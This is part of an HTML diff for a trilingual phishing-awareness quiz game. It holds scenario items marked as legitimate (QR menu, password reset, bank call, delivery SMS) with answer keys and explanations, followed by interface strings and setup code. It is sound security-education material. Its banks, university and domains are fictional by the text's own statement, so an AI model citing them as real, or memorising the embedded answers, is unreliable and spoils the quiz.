+ "context":{"ar":"جلست في مقهى. الرمز مطبوع مباشرة على القائمة البلاستيكية مثل باقي النص، وليس ملصقًا.","en":"You sit down in a café. The code is printed directly on the plastic menu like the rest of the text, not stuck on.","fr":"Vous vous asseyez dans un café. Le code est imprimé directement sur le menu plastifié comme le reste du texte, pas collé."},
+ "scene":{"kind":"qr","place":"menu","seed":"r05",
+  "title":{"ar":"مقهى النخلة","en":"Café Nakhla","fr":"Café Nakhla"},
+  "items":[[{"ar":"شاي بالنعناع","en":"Mint tea","fr":"Thé à la menthe"},"60 MRU"],[{"ar":"قهوة","en":"Coffee","fr":"Café"},"80 MRU"],[{"ar":"عصير بيصام","en":"Hibiscus juice","fr":"Jus de bissap"},"70 MRU"],[{"ar":"فطيرة بالتمر","en":"Date pastry","fr":"Gâteau aux dattes"},"90 MRU"]],
+  "text":{"ar":"امسح لرؤية القائمة الكاملة","en":"Scan to see the full menu","fr":"Scannez pour voir le menu complet"},
+  "inspect":[{"k":{"ar":"محتوى الرمز","en":"What the QR contains","fr":"Contenu du QR code"},"v":"https://cafe-nakhla.mr/menu"},
+   {"k":{"ar":"ماذا يطلب؟","en":"What does it ask for?","fr":"Que demande-t-il ?"},"v":{"ar":"يعرض القائمة والأسعار فقط: لا دفع ولا تسجيل دخول ولا تطبيق.","en":"It only shows the menu and prices: no payment, no sign-in, no app.","fr":"Il affiche seulement le menu et les prix : ni paiement, ni connexion, ni application."}}]},
+ "explanation":{"ar":"الرمز جزء من القائمة المطبوعة، ويقود إلى موقع المقهى نفسه، ويعرض القائمة فقط. رمز QR ليس خطيرًا بذاته: الخطر هو الملصق المضاف، والصفحة التي تطلب بيانات أو دفعًا.","en":"The code is part of the printed menu, leads to the café's own site and only shows the menu. A QR code isn't dangerous in itself: the danger is an added sticker, or a page that asks for data or payment.","fr":"Le code fait partie du menu imprimé, mène au site du café et n'affiche que le menu. Un QR code n'est pas dangereux en soi : le danger, c'est l'autocollant ajouté ou la page qui demande des données ou un paiement."},
+ "indices":[{"ar":"مطبوع على القائمة، وليس ملصقًا مضافًا.","en":"Printed on the menu, not an added sticker.","fr":"Imprimé sur le menu, pas un autocollant ajouté."},{"ar":"يقود إلى موقع المقهى نفسه.","en":"Leads to the café's own site.","fr":"Mène au site du café lui-même."},{"ar":"يعرض القائمة فقط، بلا دفع ولا بيانات.","en":"Shows the menu only: no payment, no data.","fr":"Affiche seulement le menu : ni paiement, ni données."}]},
+{"id":"r06","type":"email","difficulty":2,"answer":"legit",
+ "context":{"ar":"ضغطت للتو «نسيت كلمة السر» في موقع الجامعة u-almanara.mr.","en":"You just clicked “Forgot password” on the university site u-almanara.mr.","fr":"Vous venez de cliquer sur « Mot de passe oublié » sur le site de l'université u-almanara.mr."},
+ "scene":{"kind":"email","fromName":{"ar":"جامعة المنارة – الحسابات","en":"Al-Manara University – Accounts","fr":"Université Al-Manara – Comptes"},"fromAddr":"no-reply@u-almanara.mr","time":"21:08",
+  "subject":{"ar":"إعادة تعيين كلمة السر","en":"Reset your password","fr":"Réinitialisation du mot de passe"},
+  "body":{"ar":"مرحبًا،\nتلقّينا قبل دقيقة طلبًا لإعادة تعيين كلمة سر حسابك. هذا الرابط صالح 15 دقيقة ولمرة واحدة.\nإن لم تطلب ذلك، تجاهل هذه الرسالة: كلمة سرك الحالية لن تتغير.","en":"Hello,\nA minute ago we received a request to reset your account password. This link is valid for 15 minutes and works once.\nIf you didn't ask for this, ignore this email: your current password will not change.","fr":"Bonjour,\nNous avons reçu il y a une minute une demande de réinitialisation de votre mot de passe. Ce lien est valable 15 minutes, une seule fois.\nSi vous n'avez rien demandé, ignorez ce message : votre mot de passe actuel ne changera pas."},
+  "btn":{"ar":"تعيين كلمة سر جديدة","en":"Set a new password","fr":"Choisir un nouveau mot de passe"},
+  "inspect":[{"k":{"ar":"وجهة الزر","en":"Where the button goes","fr":"Destination du bouton"},"v":"https://login.u-almanara.mr/reset?t=8f2c91"},
+   {"k":{"ar":"المرسل الحقيقي","en":"Real sender","fr":"Expéditeur réel"},"v":"no-reply@u-almanara.mr"}]},
+ "explanation":{"ar":"أنت طلبت إعادة التعيين قبل دقيقة، والرسالة من نطاق الجامعة، والزر يقود إلى login.u-almanara.mr. لا تهديد فيها، بل تقول لك «تجاهلها إن لم تطلبها». هذا رابط متوقع، فاستعمله.","en":"You asked for the reset a minute ago, the email comes from the university domain and the button leads to login.u-almanara.mr. No threats; it even says “ignore it if you didn't ask”. It's an expected link, so use it.","fr":"Vous avez demandé la réinitialisation il y a une minute, l'e-mail vient du domaine de l'université et le bouton mène à login.u-almanara.mr. Aucune menace ; il dit même « ignorez si vous n'avez rien demandé ». C'est un lien attendu : utilisez-le."},
+ "indices":[{"ar":"أنت طلبتها قبل دقيقة.","en":"You requested it a minute ago.","fr":"Vous l'avez demandé il y a une minute."},{"ar":"المرسل ووجهة الزر من نطاق u-almanara.mr.","en":"Sender and button both use the u-almanara.mr domain.","fr":"Expéditeur et bouton sur le domaine u-almanara.mr."},{"ar":"بلا تهديد: «تجاهلها إن لم تطلبها».","en":"No threat: “ignore it if you didn't ask”.","fr":"Aucune menace : « ignorez si vous n'avez rien demandé »."}]},
+{"id":"r07","type":"call","difficulty":3,"answer":"legit",
+ "context":{"ar":"تلقيت هذه المكالمة ظهرًا. الرقم المطبوع خلف بطاقتك البنكية هو +222 45 25 00 00.","en":"You get this call at midday. The number printed on the back of your bank card is +222 45 25 00 00.","fr":"Vous recevez cet appel à midi. Le numéro imprimé au dos de votre carte est le +222 45 25 00 00."},
+ "scene":{"kind":"call","video":false,"name":{"ar":"بنك الواحة","en":"Oasis Bank","fr":"Banque Oasis"},"number":"+222 45 25 00 00",
+  "lines":[{"who":{"ar":"الموظفة","en":"Agent","fr":"Conseillère"},"t":{"ar":"مرحبًا، معك قسم مكافحة الاحتيال في بنك الواحة. لاحظنا عملية دفع غير معتادة ببطاقتك قبل قليل.","en":"Hello, this is the Oasis Bank fraud team. We noticed an unusual card payment a moment ago.","fr":"Bonjour, ici le service anti-fraude de la Banque Oasis. Nous avons remarqué un paiement inhabituel avec votre carte il y a un instant."}},
+   {"who":{"ar":"الموظفة","en":"Agent","fr":"Conseillère"},"t":{"ar":"لن أطلب منك أي رمز أو كلمة سر. من فضلك أغلق الخط واتصل بنا بنفسك على الرقم المطبوع خلف بطاقتك، وسنراجع العملية معًا.","en":"I won't ask you for any code or password. Please hang up and call us yourself on the number printed on the back of your card, and we'll review the payment together.","fr":"Je ne vous demanderai aucun code ni mot de passe. Raccrochez et rappelez-nous vous-même au numéro imprimé au dos de votre carte, et nous vérifierons ensemble."}}],
+  "inspect":[{"k":{"ar":"ماذا يطلب منك؟","en":"What are you asked to do?","fr":"Que vous demande-t-on ?"},"v":{"ar":"لا رمز ولا كلمة سر ولا تحويل: فقط أن تتصل أنت بالرقم الرسمي.","en":"No code, no password, no transfer: only that you call the official number yourself.","fr":"Ni code, ni mot de passe, ni virement : seulement de rappeler vous-même le numéro officiel."}},
+   {"k":{"ar":"الرقم الرسمي","en":"The official number","fr":"Le numéro officiel"},"v":{"ar":"الرقم خلف بطاقتك هو +222 45 25 00 00، وأنت من سيطلبه.","en":"The number on your card is +222 45 25 00 00, and you will be the one dialling it.","fr":"Le numéro au dos de votre carte est le +222 45 25 00 00, et c'est vous qui le composerez."}}]},
+ "explanation":{"ar":"هذه طريقة البنوك الجادة: تنبّهك، ولا تطلب أي معلومة، وتطلب أن تتصل أنت بالرقم الرسمي. حتى لو كان المتصل محتالًا (فالرقم الظاهر يمكن تزويره)، فلن يربح شيئًا، لأنك ستتصل بالبنك الحقيقي بنفسك.","en":"This is how serious banks work: they alert you, ask for nothing and tell you to call the official number yourself. Even if the caller were a scammer (caller ID can be faked), they'd gain nothing, because you'll be calling the real bank yourself.","fr":"C'est ainsi que travaillent les banques sérieuses : elles vous alertent, ne demandent rien et vous invitent à rappeler le numéro officiel. Même si l'appelant était un escroc (le numéro affiché peut être falsifié), il n'y gagnerait rien, puisque c'est vous qui appellerez la vraie banque."},
+ "indices":[{"ar":"لا يطلب أي رمز أو كلمة سر.","en":"Asks for no code or password.","fr":"Ne demande ni code ni mot de passe."},{"ar":"يطلب أن تتصل أنت بالرقم الرسمي.","en":"Asks you to call the official number yourself.","fr":"Vous invite à rappeler vous-même le numéro officiel."},{"ar":"لا ضغط ولا سرية ولا تحويل.","en":"No pressure, no secrecy, no transfer.","fr":"Ni pression, ni secret, ni virement."}]},
+{"id":"r08","type":"image","difficulty":1,"answer":"legit",
+ "context":{"ar":"أحمد مندوب فصلك، ويرسل دائمًا الإعلانات في مجموعة الفصل.","en":"Ahmed is your class representative and always posts announcements in the class group.","fr":"Ahmed est le délégué de votre classe et publie toujours les annonces dans le groupe."},
+ "scene":{"kind":"chat","contact":{"ar":"مجموعة L2 إعلام آلي","en":"L2 Computer Science group","fr":"Groupe L2 Informatique"},"sub":{"ar":"أحمد، مريم، و38 آخرون","en":"Ahmed, Mariem and 38 others","fr":"Ahmed, Mariem et 38 autres"},
+  "msgs":[{"from":{"ar":"أحمد (مندوب الفصل)","en":"Ahmed (class rep)","fr":"Ahmed (délégué)"},"time":"12:05","doc":{"style":"table","title":{"ar":"جدول امتحانات S5 – ديسمبر 2026","en":"S5 exam timetable – December 2026","fr":"Calendrier des examens S5 – décembre 2026"},
+     "head":[{"ar":"المادة","en":"Subject","fr":"Matière"},{"ar":"اليوم","en":"Day","fr":"Jour"},{"ar":"القاعة","en":"Room","fr":"Salle"}],
+     "rows":[[{"ar":"الشبكات","en":"Networks","fr":"Réseaux"},{"ar":"الاثنين 14","en":"Mon 14","fr":"Lun. 14"},"B12"],[{"ar":"قواعد البيانات","en":"Databases","fr":"Bases de données"},{"ar":"الأربعاء 16","en":"Wed 16","fr":"Mer. 16"},"A03"],[{"ar":"الخوارزميات","en":"Algorithms","fr":"Algorithmique"},{"ar":"الخميس 17","en":"Thu 17","fr":"Jeu. 17"},"B12"]]}},
+   {"from":{"ar":"أحمد (مندوب الفصل)","en":"Ahmed (class rep)","fr":"Ahmed (délégué)"},"time":"12:05","t":{"ar":"هذا جدول الامتحانات من الإدارة 📌 نفس المعلّق على لوحة القسم.","en":"Here's the exam timetable from the office 📌 same as the one on the department board.","fr":"Voici le calendrier des examens de l'administration 📌 le même que sur le panneau du département."}}],
+  "inspect":[{"k":{"ar":"نوع الرسالة","en":"Message type","fr":"Type de message"},"v":{"ar":"صورة عادية تظهر داخل المحادثة، وليست ملفًا ولا رابطًا.","en":"A normal picture shown in the chat, not a file or a link.","fr":"Une simple image affichée dans la discussion, ni fichier ni lien."}},
+   {"k":{"ar":"المرسل","en":"Sender","fr":"Expéditeur"},"v":{"ar":"رقم أحمد المحفوظ نفسه، مع تاريخ طويل من الرسائل في المجموعة.","en":"Ahmed's same saved number, with a long history of messages in the group.","fr":"Le même numéro enregistré d'Ahmed, avec un long historique dans le groupe."}}]},
+ "explanation":{"ar":"صورة من شخص معروف، في سياقه المعتاد، تطابق ما في لوحة القسم، ولا تطلب منك أي شيء. ليس كل ما يصل في المحادثات مشبوهًا.","en":"A picture from someone you know, in the usual context, matching the department board and asking nothing of you. Not everything in chats is suspicious.","fr":"Une image d'une personne connue, dans son contexte habituel, qui correspond au panneau du département et ne demande rien. Tout ce qui arrive par messagerie n'est pas suspect."},
+ "indices":[{"ar":"مرسل معروف في سياقه المعتاد.","en":"A known sender in the usual context.","fr":"Un expéditeur connu, dans son contexte habituel."},{"ar":"يطابق لوحة القسم.","en":"Matches the department board.","fr":"Correspond au panneau du département."},{"ar":"صورة فقط: لا رابط ولا طلب.","en":"Just a picture: no link, no request.","fr":"Juste une image : ni lien, ni demande."}]},
+{"id":"r09","type":"video","difficulty":1,"answer":"legit",
+ "context":{"ar":"حضرت زفاف ابنة خالتك مريم يوم السبت الماضي.","en":"You attended your cousin Mariem's wedding last Saturday.","fr":"Vous étiez au mariage de votre cousine Mariem samedi dernier."},
+ "scene":{"kind":"chat","contact":{"ar":"العائلة 💛","en":"Family 💛","fr":"Famille 💛"},"sub":{"ar":"خالتي فاطمة، أبي، و12 آخرون","en":"Aunt Fatimetou, Dad and 12 others","fr":"Tante Fatimetou, Papa et 12 autres"},
+  "msgs":[{"from":{"ar":"خالتي فاطمة","en":"Aunt Fatimetou","fr":"Tante Fatimetou"},"time":"21:10","video":{"theme":"wedding","dur":"3:12","title":"VID-20261205-0012.mp4"}},
+   {"from":{"ar":"خالتي فاطمة","en":"Aunt Fatimetou","fr":"Tante Fatimetou"},"time":"21:10","t":{"ar":"فيديو زفاف مريم 🎉💍 شكرًا لكل من حضر!","en":"Mariem's wedding video 🎉💍 thanks to everyone who came!","fr":"La vidéo du mariage de Mariem 🎉💍 merci à tous ceux qui sont venus !"}}],
+  "inspect":[{"k":{"ar":"نوع الملف","en":"File type","fr":"Type de fichier"},"v":"VID-20261205-0012.mp4"},
+   {"k":{"ar":"ماذا يحدث عند فتحه؟","en":"What happens when you open it?","fr":"Que se passe-t-il à l'ouverture ?"},"v":{"ar":"يشتغل الفيديو مباشرة داخل المحادثة، دون رابط ولا تسجيل دخول.","en":"The video plays right in the chat, with no link and no sign-in.","fr":"La vidéo se lit directement dans la discussion, sans lien ni connexion."}}]},
+ "explanation":{"ar":"فيديو مرسل مباشرة (وليس رابطًا)، من قريبتك في مجموعة العائلة، عن حدث حضرته فعلًا، ولا يُطلب منك شيء. قارنه بـ«هل هذا أنت في الفيديو؟» التي تطلب الدخول إلى موقع.","en":"A video sent directly (not a link), from your aunt in the family group, about an event you really attended, and nothing is asked of you. Compare it with “Is this you in the video?”, which asks you to sign in to a site.","fr":"Une vidéo envoyée directement (pas un lien), par votre tante dans le groupe familial, sur un événement auquel vous avez assisté, sans rien vous demander. Comparez avec « C'est toi dans la vidéo ? » qui exige de se connecter à un site."},
+ "indices":[{"ar":"حدث حضرته فعلًا.","en":"An event you really attended.","fr":"Un événement auquel vous avez assisté."},{"ar":"ملف فيديو مباشر، لا رابط.","en":"A direct video file, not a link.","fr":"Un fichier vidéo direct, pas un lien."},{"ar":"من قريبة معروفة في مجموعة العائلة.","en":"From a known relative in the family group.","fr":"D'une parente connue dans le groupe familial."}]},
+{"id":"r10","type":"email","difficulty":3,"answer":"legit",
+ "context":{"ar":"قالت أستاذة قواعد البيانات في حصة الأمس إنها ستضع نص المشروع اليوم على Drive الجامعة.","en":"In yesterday's class, your Databases professor said she'd put the project brief on the university Drive today.","fr":"Hier en cours, votre professeure de Bases de données a annoncé qu'elle déposerait le sujet du projet aujourd'hui sur le Drive de l'université."},
+ "scene":{"kind":"email","fromName":{"ar":"د. خديجة سالم","en":"Dr Khadijetou Salem","fr":"Dr Khadijetou Salem"},"fromAddr":"k.salem@u-almanara.mr","time":"10:47",
+  "subject":{"ar":"نص المشروع النهائي – قواعد البيانات","en":"Final project brief – Databases","fr":"Sujet du projet final – Bases de données"},
+  "body":{"ar":"مرحبًا بالجميع،\nكما أعلنتُ في حصة الأمس، تجدون نص المشروع النهائي على Drive الجامعة.\nآخر أجل للتسليم: 21 ديسمبر. بالتوفيق!","en":"Hello everyone,\nAs I announced in yesterday's class, you'll find the final project brief on the university Drive.\nDeadline: 21 December. Good luck!","fr":"Bonjour à tous,\nComme annoncé hier en cours, vous trouverez le sujet du projet final sur le Drive de l'université.\nDate limite de rendu : 21 décembre. Bon courage !"},
+  "btn":{"ar":"فتح في Drive الجامعة","en":"Open in university Drive","fr":"Ouvrir dans le Drive de l'université"},
+  "inspect":[{"k":{"ar":"وجهة الزر","en":"Where the button goes","fr":"Destination du bouton"},"v":"https://drive.u-almanara.mr/s/BD-projet-2026"},
+   {"k":{"ar":"المرسل الحقيقي","en":"Real sender","fr":"Expéditeur réel"},"v":"k.salem@u-almanara.mr"}]},
+ "explanation":{"ar":"الرسالة تطابق ما أعلنته الأستاذة بنفسها في الحصة، ومرسلها ونطاق الرابط (drive.u-almanara.mr) يخصان الجامعة. الرابط ليس خطرًا بذاته عندما تكون الوجهة متوقعة ومؤكدة.","en":"The email matches what the professor announced in class herself, and both the sender and the link's domain (drive.u-almanara.mr) belong to the university. A link isn't dangerous in itself when the destination is expected and verified.","fr":"Le message correspond à ce que la professeure a annoncé elle-même en cours, et l'expéditeur comme le domaine du lien (drive.u-almanara.mr) appartiennent à l'université. Un lien n'est pas dangereux en soi quand la destination est attendue et vérifiée."},
+ "indices":[{"ar":"أُعلن عنه في الحصة مسبقًا.","en":"Announced in class beforehand.","fr":"Annoncé en cours à l'avance."},{"ar":"المرسل والرابط من نطاق u-almanara.mr.","en":"Sender and link on the u-almanara.mr domain.","fr":"Expéditeur et lien sur le domaine u-almanara.mr."},{"ar":"لا استعجال ولا طلب كلمة سر أو مال.","en":"No rush, no request for a password or money.","fr":"Pas d'urgence, ni mot de passe ni argent demandé."}]},
+{"id":"r11","type":"chat","difficulty":1,"answer":"legit",
+ "context":{"ar":"يحيى زميلك في الفصل، ولاحظت فعلًا أنه غاب اليوم.","en":"Yahya is your classmate, and you did notice he was absent today.","fr":"Yahya est votre camarade de classe, et vous avez bien remarqué son absence aujourd'hui."},
+ "scene":{"kind":"chat","contact":{"ar":"يحيى – زميل","en":"Yahya – classmate","fr":"Yahya – camarade"},"sub":{"ar":"آخر ظهور قبل 5 دقائق","en":"last seen 5 min ago","fr":"vu il y a 5 min"},
+  "msgs":[{"t":{"ar":"سلام 👋 كنت مريضًا اليوم ولم أحضر 🤒","en":"Hi 👋 I was sick today and missed class 🤒","fr":"Salut 👋 j'étais malade aujourd'hui, je n'ai pas pu venir 🤒"},"time":"19:40"},
+   {"t":{"ar":"هل يمكنك أن ترسل لي ملخص درس الشبكات؟ وسأعيد لك الكراس غدًا إن شاء الله.","en":"Could you send me your summary of the Networks lesson? I'll give your notebook back tomorrow.","fr":"Tu peux m'envoyer ton résumé du cours de Réseaux ? Je te rends ton cahier demain."},"time":"19:41"}],
+  "inspect":[{"k":{"ar":"الحساب","en":"The account","fr":"Le compte"},"v":{"ar":"رقم يحيى المحفوظ نفسه، ومحادثاتكم السابقة موجودة.","en":"Yahya's same saved number, with your previous chats.","fr":"Le même numéro enregistré de Yahya, avec vos échanges précédents."}},
+   {"k":{"ar":"ماذا يطلب؟","en":"What is he asking?","fr":"Que demande-t-il ?"},"v":{"ar":"ملخص درس فقط: لا رمز ولا مال ولا رابط.","en":"Only a lesson summary: no code, no money, no link.","fr":"Seulement un résumé de cours : ni code, ni argent, ni lien."}}]},
+ "explanation":{"ar":"طلب عادي ومنطقي من زميل تعرف أنه غاب، ولا يطلب رمزًا ولا مالًا ولا رابطًا. الحذر الزائد له ثمن أيضًا: ليست كل رسالة فخًّا.","en":"A normal, sensible request from a classmate you know was absent, with no code, money or link involved. Too much suspicion has a cost too: not every message is a trap.","fr":"Une demande normale et logique d'un camarade dont vous savez qu'il était absent, sans code, ni argent, ni lien. L'excès de méfiance a aussi un coût : tout message n'est pas un piège."},
+ "indices":[{"ar":"تعرف أنه غاب فعلًا.","en":"You know he really was absent.","fr":"Vous savez qu'il était vraiment absent."},{"ar":"طلب منطقي لا يحتوي على شيء حساس.","en":"A sensible request with nothing sensitive.","fr":"Une demande logique, sans rien de sensible."},{"ar":"الرقم نفسه والمحادثات السابقة نفسها.","en":"Same number and same chat history.","fr":"Même numéro, même historique."}]},
+{"id":"r12","type":"sms","difficulty":2,"answer":"legit",
+ "context":{"ar":"أمس طلبت كتبًا من متجر «دار الكتب» الإلكتروني واخترت الدفع عند الاستلام (4500 MRU). رقم الطلب في بريد التأكيد: SP-77120.","en":"Yesterday you ordered books from the “Dar Al-Kutub” online shop and chose cash on delivery (4500 MRU). The order number in the confirmation email: SP-77120.","fr":"Hier, vous avez commandé des livres sur la boutique en ligne « Dar Al-Kutub » avec paiement à la livraison (4500 MRU). Numéro de commande dans l'e-mail de confirmation : SP-77120."},
+ "scene":{"kind":"sms","sender":"SahelPost","time":"11:05","msgs":[{"t":{"ar":"SahelPost: طلبك SP-77120 من متجر «دار الكتب» في الطريق، ويصل اليوم بين 14:00 و17:00. الدفع نقدًا عند الاستلام: 4500 MRU. لا حاجة لأي دفع مسبق.","en":"SahelPost: your order SP-77120 from “Dar Al-Kutub” is on its way and arrives today between 14:00 and 17:00. Cash on delivery: 4500 MRU. No advance payment needed.","fr":"SahelPost : votre commande SP-77120 de « Dar Al-Kutub » est en route et arrive aujourd'hui entre 14:00 et 17:00. Paiement en espèces à la livraison : 4500 MRU. Aucun paiement préalable."}}],
+  "inspect":[{"k":{"ar":"المرسل","en":"Sender","fr":"Expéditeur"},"v":{"ar":"SahelPost — المعرّف نفسه في رسائل التوصيل السابقة.","en":"SahelPost — the same sender ID as previous delivery messages.","fr":"SahelPost — le même identifiant que les précédents messages de livraison."}},
+   {"k":{"ar":"الروابط","en":"Links","fr":"Liens"},"v":{"ar":"لا يوجد أي رابط، ولا يُطلب منك دفع شيء الآن.","en":"No link, and nothing to pay now.","fr":"Aucun lien, et rien à payer maintenant."}}]},
+ "explanation":{"ar":"رقم الطلب والمبلغ يطابقان طلبك الحقيقي، والدفع نقدًا عند الباب كما اخترت، ولا رابط ولا رسوم مفاجئة. قارنها برسالة «رسوم الجمارك» التي تطلب الدفع عبر رابط لطرد لم تطلبه.","en":"The order number and amount match your real order, payment is cash at the door as you chose, and there's no link and no surprise fee. Compare it with the “customs fee” text asking you to pay through a link for a parcel you never ordered.","fr":"Le numéro de commande et le montant correspondent à votre vraie commande, le paiement se fait en espèces comme vous l'avez choisi, sans lien ni frais surprise. Comparez avec le SMS de « frais de douane » qui demande de payer via un lien pour un colis jamais commandé."},
+ "indices":[{"ar":"رقم الطلب يطابق بريد التأكيد.","en":"The order number matches the confirmation email.","fr":"Le numéro correspond à l'e-mail de confirmation."},{"ar":"الدفع نقدًا عند الاستلام كما اخترت.","en":"Cash on delivery, as you chose.","fr":"Paiement à la livraison, comme choisi."},{"ar":"لا رابط ولا رسوم مفاجئة.","en":"No link and no surprise fee.","fr":"Ni lien, ni frais surprise."}]}
+]</script>
+
+<script>
+{
+'use strict';
+/* ---------- configuration ---------- */
+const CFG = { SUPABASE_URL: '', SUPABASE_KEY: '' }; // SUPABASE_KEY = Publishable key only
+const REMOTE = Boolean(CFG.SUPABASE_URL && CFG.SUPABASE_KEY);
+const RM = matchMedia('(prefers-reduced-motion: reduce)').matches;
+const $ = id => document.getElementById(id);
+const store = {
+  get(k, d) { try { const v = localStorage.getItem(k); return v == null ? d : JSON.parse(v); } catch (e) { return d; } },
+  set(k, v) { try { localStorage.setItem(k, JSON.stringify(v)); } catch (e) {} }
+};
+let BANK = [];
+try { BANK = JSON.parse($('banque').textContent); } catch (e) { console.error('banque', e); }
+
+/* ---------- interface texts ---------- */
+const UI = {
+ar: {
+  title:'احتيال أم حقيقية؟', langLabel:'اللغة',
+  tagline:'رسائل كما تصلك في الواقع. احكم عليها، ثم تعلّم كيف تكشف الخدعة قبل أن تعلق في الصنّارة.',
+  goldenTitle:'ثلاثة أسئلة ذهبية قبل أي ضغطة',
+  g1:'من أرسلها فعلًا؟', g1d:'الاسم الظاهر سهل التزوير: افحص العنوان والرقم والنطاق.',
+  g2:'ماذا تطلب مني؟', g2d:'رمز، كلمة سر، مال، ضغطة على رابط أو تثبيت شيء؟',
+  g3:'لماذا الاستعجال؟', g3d:'الخوف والمهلة القصيرة صُمّما لمنعك من التفكير.',
+  tip:'استعمل أزرار «افحص» قبل أن تحكم: تكشف المرسل الحقيقي ووجهة الرابط ومحتوى رمز QR والاسم الكامل للملف.',
+  nameLabel:'اسمك في الترتيب', namePh:'مثلًا: مريم', start:'🎣 ابدأ اللعب',
+  meta:'20 رسالة · من الأسهل إلى الأخبث · بالعربية والإنجليزية والفرنسية',
+  modeLocal:'🧪 وضع التجربة: الأسئلة مضمّنة في الصفحة، والترتيب محفوظ على هذا الجهاز فقط.',
+  modeRemote:'🌐 ترتيب مشترك: الأجوبة تُصحَّح على الخادم.',
+  top10:'🏆 أفضل 10 لاعبين', boardEmpty:'لا أحد بعد. كن الأول!', you:'أنت',
+  qNum:'رسالة {n} من {t}', lvl:'درجة الخبث',
+  phishBtn:'🎣 احتيال', legitBtn:'✅ حقيقية', inspect:'🔍 افحص: ',
+  next:'الرسالة التالية ←', result:'النتيجة 🏁',
+  okPhish:'✔️ أحسنت! كانت احتيالًا', okLegit:'✔️ أحسنت! كانت رسالة حقيقية',
+  koPhish:'✖️ خُدعت! كانت احتيالًا', koLegit:'✖️ شككت في رسالة حقيقية',
+  stPhish:'احتيال', stLegit:'حقيقية',
+  pIdle:'🐟 السمكة تنتظر حكمك…', pEscape:'نجت السمكة من الصنّارة! 🎉', pCaught:'علقت السمكة في الصنّارة… 🪝',
+  pHappy:'السمكة سعيدة: رسالة حقيقية! 💙', pSad:'السمكة حزينة: كانت رسالة سليمة 😢',
+  endTitle:'انتهت الجولة!', correctOf:'{c} من {t} صحيحة', pts:'⭐ {n} نقطة',
+  trusted:'احتيالات صدّقتها', doubted:'رسائل حقيقية شككت فيها', of:'من {n}',
+  fooledBy:'🧠 أنواع الرسائل التي خدعتك', fooledNone:'لا شيء! لم تخدعك أي رسالة 👏',
+  advGreat:'ممتاز! أنت صيّاد للصنّارات. شارك اللعبة مع أصدقائك وعائلتك.',
+  advPhish:'نصيحتك: قبل أي ضغطة، اسأل الأسئلة الذهبية الثلاثة واستعمل «افحص». المحتالون يقلّدون الأسماء والأصوات والوجوه.',
+  advLegit:'نصيحتك: الحذر جيد، لكن ليست كل رسالة فخًا. إن كانت متوقعة، ومن مصدر صحيح، ولا تطلب شيئًا حساسًا، فهي غالبًا حقيقية.',
+  advMix:'نصيحتك: تحقّق من المرسل الحقيقي ومن الطلب، ولا تتخذ قرارك تحت ضغط الوقت.',
+  replay:'🔁 العب مرة أخرى',
+  foot:'كل الأسماء والشركات والأرقام والروابط في هذه اللعبة خيالية، والروابط نص لا يمكن الضغط عليه.',
+  nameErr:'اكتب اسمًا من 2 إلى 20 حرفًا.', netErr:'تعذّر الاتصال بالخادم. تحقق من الإنترنت وحاول مرة أخرى.', loading:'جارٍ التحميل…',
+  smsSub:'رسالة نصية', to:'إلى: أنا', inbox:'📥 البريد الوارد', heard:'ما سمعته في المكالمة:',
+  callIn:'مكالمة صوتية واردة…', videoIn:'📹 مكالمة فيديو واردة…', live:'● مباشر',
+  types:{sms:'📱 رسالة SMS',email:'📧 بريد إلكتروني',link:'🔗 رابط',web:'🌐 صفحة ويب',qr:'🔳 رمز QR',image:'🖼️ صورة',video:'🎬 فيديو',call:'📞 مكالمة',notif:'🔔 إشعار هاتف',chat:'💬 محادثة',calendar:'📅 تقويم'}
+},
+en: {
+  title:'Phishing or real?', langLabel:'Language',
+  tagline:'Messages just as they reach you in real life. Judge them, then learn how to spot the trick before you get hooked.',
+  goldenTitle:'Three golden questions before any tap',
+  g1:'Who really sent it?', g1d:'A display name is easy to fake: check the address, number and domain.',
+  g2:'What does it want from me?', g2d:'A code, a password, money, a click or an install?',
+  g3:'Why the rush?', g3d:'Fear and short deadlines are designed to stop you thinking.',
+  tip:'Use the “Inspect” buttons before judging: they reveal the real sender, where a link goes, what a QR code contains and a file’s full name.',
+  nameLabel:'Your name for the leaderboard', namePh:'e.g. Mariem', start:'🎣 Start playing',
+  meta:'20 messages · easiest to sneakiest · Arabic, English and French',
+  modeLocal:'🧪 Demo mode: questions are built into the page and the leaderboard is stored on this device only.',
+  modeRemote:'🌐 Shared leaderboard: answers are checked on the server.',
+  top10:'🏆 Top 10 players', boardEmpty:'Nobody yet. Be the first!', you:'you',
+  qNum:'Message {n} of {t}', lvl:'Sneakiness',
+  phishBtn:'🎣 Phishing', legitBtn:'✅ Real', inspect:'🔍 Inspect: ',
+  next:'Next message →', result:'See my result 🏁',
+  okPhish:'✔️ Well done! It was phishing', okLegit:'✔️ Well done! It was a real message',
+  koPhish:'✖️ You got hooked! It was phishing', koLegit:'✖️ You doubted a real message',
+  stPhish:'PHISHING', stLegit:'REAL',
+  pIdle:'🐟 The fish is waiting for your verdict…', pEscape:'The fish escaped the hook! 🎉', pCaught:'The fish got hooked… 🪝',
+  pHappy:'Happy fish: a real message! 💙', pSad:'Sad fish: that message was safe 😢',
+  endTitle:'Round over!', correctOf:'{c} of {t} correct', pts:'⭐ {n} points',
+  trusted:'scams you trusted', doubted:'real messages you doubted', of:'of {n}',
+  fooledBy:'🧠 Message types that fooled you', fooledNone:'None! Nothing fooled you 👏',
+  advGreat:'Excellent! You are a hook spotter. Share the game with your friends and family.',
+  advPhish:'Tip: before any tap, ask the three golden questions and use “Inspect”. Scammers copy names, voices and faces.',
+  advLegit:'Tip: caution is good, but not every message is a trap. If it is expected, from the right source, and asks for nothing sensitive, it is usually real.',
+  advMix:'Tip: check the real sender and what is being asked, and never decide under time pressure.',
+  replay:'🔁 Play again',
+  foot:'All names, companies, numbers and links in this game are fictional, and links are plain text that cannot be clicked.',
+  nameErr:'Enter a name of 2 to 20 characters.', netErr:'Could not reach the server. Check your connection and try again.', loading:'Loading…',
+  smsSub:'Text message', to:'To: me', inbox:'📥 Inbox', heard:'What you hear on the call:',
+  callIn:'Incoming voice call…', videoIn:'📹 Incoming video call…', live:'● Live',
+  types:{sms:'📱 SMS',email:'📧 Email',link:'🔗 Link',web:'🌐 Web page',qr:'🔳 QR code',image:'🖼️ Image',video:'🎬 Video',call:'📞 Call',notif:'🔔 Phone notification',chat:'💬 Chat',calendar:'📅 Calendar'}
+},
+fr: {
+  title:'Arnaque ou vrai ?', langLabel:'Langue',
+  tagline:'Des messages tels qu’ils vous arrivent en vrai. Jugez-les, puis apprenez à repérer le piège avant de mordre à l’hameçon.',
+  goldenTitle:'Trois questions d’or avant chaque clic',
